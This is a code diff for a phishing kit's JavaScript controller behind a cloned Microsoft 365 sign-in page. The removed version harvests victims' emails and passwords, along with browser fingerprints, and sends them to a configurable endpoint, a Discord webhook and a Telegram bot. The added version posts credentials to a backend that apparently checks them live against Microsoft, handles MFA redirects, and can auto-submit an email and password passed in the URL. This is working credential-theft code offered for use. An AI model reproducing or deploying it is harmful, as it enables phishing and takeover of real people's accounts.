@@ -1,14 +1,5 @@
-/* Static harvester — GitHub Pages mode only. Classic script, no imports. */
-
-const CONFIG = {
-  // Where captures go. Leave blank to only log to console.
-  endpoint: "",
-  // "json" | "text"  — "text" avoids the CORS preflight (Apps Script, etc.)
-  mode: "json",
-  // Optional extras
-  discordWebhook: "",
-  telegram: { token: "", chat: "" }
-};
+/* Replica controller — validates against the Worker, which validates
+   against Microsoft. Nothing advances on a wrong password. */
 
 (function () {
   "use strict";
@@ -18,6 +9,7 @@ const CONFIG = {
   const RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
   let email = "";
+  let next = "/__done";
 
   function show(name) {
     for (const id of steps) {
@@ -26,25 +18,33 @@ const CONFIG = {
     }
   }
 
-  function err(box, text) {
-    if (!box) return;
-    if (text && $("passErrText") && box.id === "passErr") $("passErrText").textContent = text;
-    box.hidden = false;
+  function overlay(on) {
+    const o = $("overlay");
+    if (o) o.classList.toggle("show", !!on);
   }
 
-  function hide() {
-    $("emailErr") && ($("emailErr").hidden = true);
-    $("passErr") && ($("passErr").hidden = true);
+  function clearErrors() {
+    const a = $("emailErr"); if (a) a.hidden = true;
+    const b = $("passErr"); if (b) b.hidden = true;
+  }
+
+  function errEmail(text) {
+    const t = $("emailErrText");
+    if (t && text) t.textContent = text;
+    const b = $("emailErr"); if (b) b.hidden = false;
+  }
+
+  function errPass(text) {
+    const t = $("passErrText");
+    if (t && text) t.textContent = text;
+    const b = $("passErr"); if (b) b.hidden = false;
   }
 
   function fp() {
     const out = {
-      timezone: "",
-      screen: "",
-      platform: navigator.platform || "",
+      timezone: "", screen: "", platform: navigator.platform || "",
       languages: (navigator.languages || []).join(","),
-      hardware: navigator.hardwareConcurrency || 0,
-      canvas: ""
+      hardware: navigator.hardwareConcurrency || 0, canvas: ""
     };
     try { out.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
     out.screen = `${screen.width}x${screen.height}x${screen.colorDepth}`;
@@ -53,144 +53,152 @@ const CONFIG = {
       const x = c.getContext("2d");
       x.textBaseline = "top";
       x.font = "14px Arial";
-      x.fillText("m365-signin-clone", 2, 2);
+      x.fillText("m365-signin-replica", 2, 2);
       out.canvas = c.toDataURL().slice(-64);
     } catch (e) {}
     return out;
   }
 
-  const TIMEOUT = 6000;
+  function busy(on) {
+    const a = $("nextBtn"); if (a) a.disabled = on;
+    const b = $("signInBtn"); if (b) b.disabled = on;
+    overlay(on);
+  }
 
-  async function send(payload) {
-    const data = {
-      ...payload,
-      userAgent: navigator.userAgent,
-      fingerprint: fp(),
-      referrer: document.referrer,
-      at: new Date().toISOString()
-    };
+  function goEmail(focus) {
+    clearErrors();
+    show("step-email");
+    if (focus !== false) { const i = $("email"); if (i) i.focus(); }
+  }
 
-    const ctl = new AbortController();
-    const timer = setTimeout(() => ctl.abort(), TIMEOUT);
-    const opts = (headers, body) => ({ method: "POST", headers, body, signal: ctl.signal });
+  function goPassword(value) {
+    email = value;
+    clearErrors();
 
-    const jobs = [];
+    const shown = $("shownEmail");
+    if (shown) shown.textContent = email;
 
-    if (CONFIG.endpoint) {
-      const text = JSON.stringify(data);
-      jobs.push(fetch(CONFIG.endpoint, opts(
-        { "Content-Type": CONFIG.mode === "text" ? "text/plain;charset=UTF-8" : "application/json" },
-        text
-      )));
-    }
+    show("step-password");
 
-    if (CONFIG.discordWebhook) {
-      const c = [
-        "**M365 capture**",
-        `email: \`${data.email || "-"}\``,
-        `password: \`${data.password || "-"}\``,
-        `ua: ${data.userAgent}`
-      ].join("\n").slice(0, 1900);
-      jobs.push(fetch(CONFIG.discordWebhook, opts({ "Content-Type": "application/json" }, JSON.stringify({ content: c }))));
-    }
+    const p = $("password");
+    if (p) { p.value = ""; p.focus(); }
+  }
 
-    if (CONFIG.telegram.token && CONFIG.telegram.chat) {
-      const fd = new FormData();
-      fd.append("chat_id", CONFIG.telegram.chat);
-      fd.append("disable_web_page_preview", "true");
-      fd.append("text", [
-        "M365 CREDS",
-        `login: ${data.email || "-"}`,
-        `password: ${data.password || "-"}`,
-        `ua: ${data.userAgent}`
-      ].join("\n").slice(0, 3900));
-      jobs.push(fetch(`https://api.telegram.org/bot${CONFIG.telegram.token}/sendMessage`, opts(null, fd)));
-    }
-
+  async function submitPassword(pw) {
+    busy(true);
     try {
-      if (!jobs.length) { console.log("capture", data); return; }
-      await Promise.allSettled(jobs);
+      const r = await fetch("/api/login", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          email,
+          password: pw,
+          fp: fp(),
+          ua: navigator.userAgent,
+          ref: document.referrer
+        })
+      });
+
+      let d = {};
+      try { d = await r.json(); } catch (e) {}
+
+      if (d && d.ok) {
+        next = d.next || "/__done";
+
+        if (d.mfa) { location.href = next; return; }
+
+        const ds = $("dontShow");
+        try {
+          if (localStorage.getItem("__ds") === "1" && ds) ds.checked = true;
+        } catch (e) {}
+
+        show("step-kmsi");
+        return;
+      }
+
+      if (d && d.code === "no_account") {
+        goEmail(false);
+        errEmail(d.message || "That Microsoft account doesn't exist. Enter a different account.");
+        return;
+      }
+
+      errPass((d && d.message) || "Your account or password is incorrect.");
+    } catch (e) {
+      errPass("Network error. Check your connection and try again.");
     } finally {
-      clearTimeout(timer);
+      busy(false);
     }
   }
 
-  function overlay(on) {
-    const o = $("overlay");
-    if (o) o.classList.toggle("show", !!on);
-  }
+  /* ---------------- prefill ---------------- */
+  /* #user@contoso.com        -> straight to the password page
+     #user@contoso.com|secret -> straight to the password page, auto-submit */
 
-  /* prefill */
-  const hash = decodeURIComponent(location.hash.slice(1) || "").replace(/^\/+/, "").trim();
-  if (hash && RE.test(hash)) {
-    const i = $("email");
-    if (i) i.value = hash;
+  (function prefill() {
+    const raw = decodeURIComponent((location.hash || "").slice(1) || "")
+      .replace(/^\/+/, "").trim();
+    if (!raw) return;
+
+    let addr = raw;
+    let pw = "";
+
+    const bar = raw.indexOf("|");
+    if (bar > -1) {
+      addr = raw.slice(0, bar);
+      pw = raw.slice(bar + 1);
+    }
+
+    addr = addr.trim();
+    if (!RE.test(addr)) return;
+
+    const input = $("email");
+    if (input) input.value = addr;
+
     try { history.replaceState(null, "", location.pathname + location.search); } catch (e) {}
-  }
+
+    goPassword(addr);
+
+    if (pw) {
+      const p = $("password");
+      if (p) p.value = pw;
+      submitPassword(pw);
+    }
+  })();
+
+  /* ---------------- wiring ---------------- */
 
   const form = $("form");
   if (!form) return;
 
-  form.addEventListener("submit", async (e) => {
+  form.addEventListener("submit", (e) => {
     e.preventDefault();
-    hide();
+    clearErrors();
 
-    const emailInput = $("email");
-    const passInput = $("password");
-
-    const onEmail = !$("step-email").hidden;
-
-    if (onEmail) {
-      const v = (emailInput.value || "").trim();
-      if (!RE.test(v)) { err($("emailErr")); return; }
-      email = v;
-      const shown = $("shownEmail");
-      if (shown) shown.textContent = email;
-      show("step-password");
-      passInput && passInput.focus();
+    if (!$("step-email").hidden) {
+      const v = (($("email") || {}).value || "").trim();
+      if (!RE.test(v)) { errEmail(); return; }
+      goPassword(v);
       return;
     }
 
-    const pw = passInput.value || "";
-    if (!pw) { err($("passErr"), "Please enter the password for your account."); return; }
-
-    overlay(true);
-    try {
-      await send({ email, password: pw, step: "password" });
-    } catch (e) {
-      console.error(e);
-    } finally {
-      overlay(false);
+    if (!$("step-password").hidden) {
+      const pw = ($("password") || {}).value || "";
+      if (!pw) { errPass("Please enter the password for your account."); return; }
+      submitPassword(pw);
     }
-    show("step-kmsi");
   });
 
-  $("backBtn") && $("backBtn").addEventListener("click", () => {
-    hide();
-    show("step-email");
-  });
+  $("backBtn") && $("backBtn").addEventListener("click", () => goEmail());
 
   for (const b of document.querySelectorAll("[data-options]")) {
     b.addEventListener("click", () => {
       const i = $("email");
-      if (i) i.focus();
+      if (i && !$("step-email").hidden) i.focus();
     });
   }
 
-  async function finish(kmsi) {
-    overlay(true);
-    try {
-      await send({ email, password: $("password").value || "", kmsi, step: "kmsi" });
-    } catch (e) {
-      console.error(e);
-    } finally {
-      overlay(false);
-    }
-    show("step-done");
-  }
-
-  $("yesBtn") && $("yesBtn").addEventListener("click", () => finish(true));
-  $("noBtn") && $("noBtn").addEventListener("click", () => finish(false));
+  $("yesBtn") && $("yesBtn").addEventListener("click", () => { location.href = next; });
+  $("noBtn") && $("noBtn").addEventListener("click", () => { location.href = next; });
 
   $("dontShow") && $("dontShow").addEventListener("change", () => {
     try { localStorage.setItem("__ds", $("dontShow").checked ? "1" : "0"); } catch (e) {}
